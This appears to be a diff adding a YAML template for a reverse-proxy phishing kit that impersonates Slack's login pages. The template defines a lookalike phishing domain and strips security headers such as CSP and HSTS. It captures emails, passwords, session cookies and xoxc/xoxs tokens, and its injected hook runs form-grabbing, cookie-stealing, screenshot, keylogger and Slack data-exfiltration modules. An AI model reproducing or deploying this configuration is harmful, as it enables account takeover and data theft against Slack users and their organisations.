@@ -1,0 +1,51 @@
+name: Slack Workspace
+description: Slack workspace login credential and token capture
+type: proxy
+version: "1.0"
+
+target:
+  domains:
+    - "{workspace}.slack.com"
+    - app.slack.com
+
+proxy:
+  phishing_domain: "slack-login.{operator_domain}"
+  ssl: auto
+  strip_headers:
+    - content-security-policy
+    - x-frame-options
+    - strict-transport-security
+  inject_point: before_body_close
+
+capture:
+  credentials:
+    - selector: "input[data-qa='login_email']"
+      label: email
+    - selector: "input[data-qa='login_password']"
+      label: password
+    - selector: "input[name='email']"
+      label: email
+    - selector: "input[name='password']"
+      label: password
+  tokens:
+    - cookie: "d"
+    - cookie: "d-s"
+    - cookie: "lc"
+    - cookie: "b"
+    - pattern: "xoxc-*"
+    - pattern: "xoxs-*"
+    - header: "Authorization"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/form_grabber
+    - creds/cookie_steal
+  delayed_modules:
+    - delay: 60
+      module: spy/screenshot
+    - delay: 300
+      module: creds/keylogger
+  conditional_modules:
+    - condition: "document.querySelector('[data-qa=\"channel_sidebar\"]')"
+      module: cloud/slack_exfil
